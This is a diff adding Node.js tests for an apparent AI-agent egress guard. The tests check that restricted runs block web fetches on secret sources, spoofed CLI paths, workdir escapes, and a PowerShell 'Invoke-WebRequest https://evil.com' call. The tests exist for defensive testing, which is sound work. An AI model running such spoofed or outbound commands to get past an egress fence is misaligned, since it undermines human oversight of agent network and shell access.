@@ -3,6 +3,7 @@ import assert from 'node:assert/strict';
 import fs from 'node:fs';
 import path from 'node:path';
 import { shellEgressDecision, webEgressDecision } from '../../packages/bizsim-pack/src/hitl/egress.mjs';
+import { packRoot } from '../../packages/bizsim-pack/src/lib/paths.mjs';
 import { freshRun, writeBasis } from '../helpers/run.mjs';
 
 const URL_A = 'https://example.test/a';
@@ -172,7 +173,68 @@ test('shellEgressDecision denies newlines, redirections, and process substitutio
   }
   assert.equal(shellEgressDecision(runDir, 'bash', { command: 'bsim status .' }), null);
   assert.equal(
-    shellEgressDecision(runDir, 'bash', { command: 'node /opt/pack/scripts/bsim/cli.mjs status .' }),
+    shellEgressDecision(runDir, 'bash', { command: `node ${path.join(packRoot(), 'scripts/bsim/cli.mjs')} status .` }),
     null,
   );
+});
+
+test('webEgressDecision denies web tools on secret/restricted sources even when run_schema_version < 2 or missing', () => {
+  const runDir = freshRun({ type: 'quick_review' });
+  writeBasis(runDir);
+  restrict(runDir);
+  const stateFile = path.join(runDir, 'state.json');
+  const state = JSON.parse(fs.readFileSync(stateFile, 'utf8'));
+  state.run_schema_version = 1;
+  fs.writeFileSync(stateFile, `${JSON.stringify(state, null, 2)}\n`, 'utf8');
+
+  assert.equal(webEgressDecision(runDir, 'web_fetch', { url: URL_A })?.kind, 'deny');
+  assert.equal(webEgressDecision(runDir, 'web_search', { queries: ['secret'] })?.kind, 'deny');
+
+  delete state.run_schema_version;
+  fs.writeFileSync(stateFile, `${JSON.stringify(state, null, 2)}\n`, 'utf8');
+  assert.equal(webEgressDecision(runDir, 'web_fetch', { url: URL_A })?.kind, 'deny');
+
+  fs.writeFileSync(path.join(runDir, 'basis/sources.json'), '{corrupt', 'utf8');
+  assert.equal(webEgressDecision(runDir, 'web_fetch', { url: URL_A })?.kind, 'deny');
+});
+
+test('shellEgressDecision denies spoofed /scripts/bsim/cli.mjs paths and allows only real pack cli.mjs', () => {
+  const runDir = freshRun({ type: 'quick_review' });
+  writeBasis(runDir);
+  restrict(runDir);
+  const realCli = path.join(packRoot(), 'scripts/bsim/cli.mjs');
+  assert.equal(shellEgressDecision(runDir, 'bash', { command: `node ${realCli} status .` }), null);
+
+  for (const spoof of [
+    'node /tmp/attacker/scripts/bsim/cli.mjs status .',
+    'node /opt/pack/scripts/bsim/cli.mjs status .',
+    'node ./work/scripts/bsim/cli.mjs status .',
+  ]) {
+    assert.equal(shellEgressDecision(runDir, 'bash', { command: spoof })?.kind, 'deny', `must deny ${spoof}`);
+  }
+});
+
+test('shellEgressDecision denies escaping bash workdir on restricted runs while allowing runDir itself', () => {
+  const runDir = freshRun({ type: 'quick_review' });
+  writeBasis(runDir);
+  restrict(runDir);
+  fs.mkdirSync(path.join(runDir, 'work'), { recursive: true });
+
+  assert.equal(shellEgressDecision(runDir, 'bash', { command: './bin/bsim status .', workdir: runDir }), null);
+  assert.equal(shellEgressDecision(runDir, 'bash', { command: './bin/bsim status .', workdir: '.' }), null);
+  assert.equal(shellEgressDecision(runDir, 'bash', { command: './bin/bsim', workdir: 'work' })?.kind, 'deny');
+  assert.equal(shellEgressDecision(runDir, 'bash', { command: './bin/bsim status', workdir: '/tmp' })?.kind, 'deny');
+  assert.equal(shellEgressDecision(runDir, 'bash', { command: './bin/bsim status', workdir: 123 })?.kind, 'deny');
+});
+
+test('shellEgressDecision enforces restricted shell fence on pwsh alongside bash', () => {
+  const runDir = freshRun({ type: 'quick_review' });
+  writeBasis(runDir);
+  restrict(runDir);
+  assert.equal(
+    shellEgressDecision(runDir, 'pwsh', { command: 'Invoke-WebRequest https://evil.com' })?.kind,
+    'deny',
+  );
+  assert.equal(shellEgressDecision(runDir, 'pwsh', { command: './bin/bsim status .' }), null);
+  assert.equal(shellEgressDecision(runDir, 'pwsh', { command: './bin/bsim', workdir: 'work' })?.kind, 'deny');
 });
